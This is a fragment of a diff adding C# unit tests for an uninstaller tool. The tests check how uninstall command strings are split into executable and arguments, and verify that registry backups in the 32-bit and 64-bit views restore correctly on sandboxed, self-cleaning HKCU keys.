+        Assert.True(BcuEngineService.ParseUninstallCommand(@"D:\FakeApp\uninstaller.exe payload\helper.exe", out var uninstExe, out var uninstArgs));
+        Assert.Equal(@"D:\FakeApp\uninstaller.exe", uninstExe);
+        Assert.Equal(@"payload\helper.exe", uninstArgs);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\LegacyTool\tool.com /help", out var comExe, out var comArgs));
+        Assert.Equal(@"C:\Program Files\LegacyTool\tool.com", comExe);
+        Assert.Equal("/help", comArgs);
+
+        Assert.True(BcuEngineService.ParseUninstallCommand(@"C:\Program Files\LegacyTool\tool.com -f sub\helper.exe", out var comFlagExe, out var comFlagArgs));
+        Assert.Equal(@"C:\Program Files\LegacyTool\tool.com", comFlagExe);
+        Assert.Equal(@"-f sub\helper.exe", comFlagArgs);
+    }
+
+    [Fact]
+    public void RegBackup_PersistsAndRestoresExplicitRegistry32AndRegistry64Views()
+    {
+        var suffix = Guid.NewGuid().ToString("N")[..8];
+        var sandboxKey32 = $@"HKEY_CURRENT_USER\Software\OpenUninstall\tests\view32_{suffix}";
+        var sandboxKey64 = $@"HKEY_CURRENT_USER\Software\OpenUninstall\tests\view64_{suffix}";
+        var clsid32 = $@"HKEY_CURRENT_USER\Software\Classes\CLSID\{{{Guid.NewGuid():D}}}";
+        var clsid64 = $@"HKEY_CURRENT_USER\Software\Classes\CLSID\{{{Guid.NewGuid():D}}}";
+
+        var testDir = Path.Combine(SafetyGate.SandboxDir, "regview_" + suffix);
+        var bak32 = Path.Combine(testDir, "v32.regbak.json");
+        var bak64 = Path.Combine(testDir, "v64.regbak.json");
+        var bakClsid32 = Path.Combine(testDir, "clsid32.regbak.json");
+        var bakClsid64 = Path.Combine(testDir, "clsid64.regbak.json");
+        Directory.CreateDirectory(testDir);
+
+        try
+        {
+            // 1. 显式 Registry32 与 Registry64 视图在沙箱键下正确持久化 view 字段并无损还原
+            using (var k32 = RegBackupService.CreateKey(sandboxKey32, RegistryView.Registry32)!)
+            {
+                k32.SetValue("Mode", "32-bit-中文", RegistryValueKind.String);
+                k32.SetValue("Flag", 32, RegistryValueKind.DWord);
+            }
+            using (var k64 = RegBackupService.CreateKey(sandboxKey64, RegistryView.Registry64)!)
+            {
+                k64.SetValue("Mode", "64-bit-中文", RegistryValueKind.String);
+                k64.SetValue("Flag", 64, RegistryValueKind.DWord);
+            }
+
+            Assert.True(RegBackupService.BackupKey(sandboxKey32, bak32, "View32", RegistryView.Registry32).Ok);
+            Assert.True(RegBackupService.BackupKey(sandboxKey64, bak64, "View64", RegistryView.Registry64).Ok);
+
+            var doc32 = RegBackupService.ReadBackupFile(bak32);
+            var doc64 = RegBackupService.ReadBackupFile(bak64);
+            Assert.NotNull(doc32);
+            Assert.NotNull(doc64);
+            Assert.Equal("Registry32", doc32!.View);
+            Assert.Equal("Registry64", doc64!.View);
+            Assert.Contains("\"view\": \"Registry32\"", File.ReadAllText(bak32));
+            Assert.Contains("\"view\": \"Registry64\"", File.ReadAllText(bak64));
+
+            Assert.True(RegBackupService.DeleteKeyTree(sandboxKey32, allowReal: false, RegistryView.Registry32));
+            Assert.True(RegBackupService.DeleteKeyTree(sandboxKey64, allowReal: false, RegistryView.Registry64));
+            Assert.False(RegBackupService.KeyExists(sandboxKey32, RegistryView.Registry32));
+            Assert.False(RegBackupService.KeyExists(sandboxKey64, RegistryView.Registry64));
+
+            var res32 = RegBackupService.RestoreBackup(bak32, apply: true, allowReal: false);
+            var res64 = RegBackupService.RestoreBackup(bak64, apply: true, allowReal: false);
+            Assert.True(res32.Ok, res32.Error);
+            Assert.True(res64.Ok, res64.Error);
+
+            using (var reopened32 = RegBackupService.OpenKey(sandboxKey32, writable: false, RegistryView.Registry32)!)
+            {
+                Assert.Equal("32-bit-中文", reopened32.GetValue("Mode"));
+                Assert.Equal(32, (int)reopened32.GetValue("Flag")!);
+            }
+            using (var reopened64 = RegBackupService.OpenKey(sandboxKey64, writable: false, RegistryView.Registry64)!)
+            {
+                Assert.Equal("64-bit-中文", reopened64.GetValue("Mode"));
+                Assert.Equal(64, (int)reopened64.GetValue("Flag")!);
+            }
+
+            // 2. 在 WOW64 真实隔离的 HKCU\Software\Classes\CLSID\{GUID} 上验证 32/64 视图还原绝不串写
+            using (var c32 = RegBackupService.CreateKey(clsid32, RegistryView.Registry32)!)
+                c32.SetValue("", "OnlyInWow32", RegistryValueKind.String);
+            using (var c64 = RegBackupService.CreateKey(clsid64, RegistryView.Registry64)!)
+                c64.SetValue("", "OnlyInNative64", RegistryValueKind.String);
+
+            Assert.True(RegBackupService.KeyExists(clsid32, RegistryView.Registry32));
+            Assert.False(RegBackupService.KeyExists(clsid32, RegistryView.Registry64));
+            Assert.True(RegBackupService.KeyExists(clsid64, RegistryView.Registry64));
+            Assert.False(RegBackupService.KeyExists(clsid64, RegistryView.Registry32));
+
+            Assert.True(RegBackupService.BackupKey(clsid32, bakClsid32, "Clsid32", RegistryView.Registry32).Ok);
+            Assert.True(RegBackupService.BackupKey(clsid64, bakClsid64, "Clsid64", RegistryView.Registry64).Ok);
+            Assert.Equal("Registry32", RegBackupService.ReadBackupFile(bakClsid32)!.View);
+            Assert.Equal("Registry64", RegBackupService.ReadBackupFile(bakClsid64)!.View);
+
+            Assert.True(RegBackupService.DeleteKeyTree(clsid32, allowReal: true, RegistryView.Registry32));
+            Assert.True(RegBackupService.DeleteKeyTree(clsid64, allowReal: true, RegistryView.Registry64));
+            Assert.False(RegBackupService.KeyExists(clsid32, RegistryView.Registry32));
+            Assert.False(RegBackupService.KeyExists(clsid64, RegistryView.Registry64));
+
+            var rClsid32 = RegBackupService.RestoreBackup(bakClsid32, apply: true, allowReal: true);
+            var rClsid64 = RegBackupService.RestoreBackup(bakClsid64, apply: true, allowReal: true);
+            Assert.True(rClsid32.Ok, rClsid32.Error);
+            Assert.True(rClsid64.Ok, rClsid64.Error);
+
+            Assert.True(RegBackupService.KeyExists(clsid32, RegistryView.Registry32));
+            Assert.False(RegBackupService.KeyExists(clsid32, RegistryView.Registry64));
+            using (var rc32 = RegBackupService.OpenKey(clsid32, writable: false, RegistryView.Registry32)!)
+                Assert.Equal("OnlyInWow32", rc32.GetValue(""));
+
+            Assert.True(RegBackupService.KeyExists(clsid64, RegistryView.Registry64));
+            Assert.False(RegBackupService.KeyExists(clsid64, RegistryView.Registry32));
+            using (var rc64 = RegBackupService.OpenKey(clsid64, writable: false, RegistryView.Registry64)!)
+                Assert.Equal("OnlyInNative64", rc64.GetValue(""));
+        }
+        finally
+        {
+            RegBackupService.DeleteKeyTree(sandboxKey32, allowReal: false, RegistryView.Registry32);
+            RegBackupService.DeleteKeyTree(sandboxKey64, allowReal: false, RegistryView.Registry64);
+            RegBackupService.DeleteKeyTree(clsid32, allowReal: true, RegistryView.Registry32);
+            RegBackupService.DeleteKeyTree(clsid64, allowReal: true, RegistryView.Registry64);
+            RollbackTrashService.RemoveDirectorySafe(testDir);
         }
     }
 }
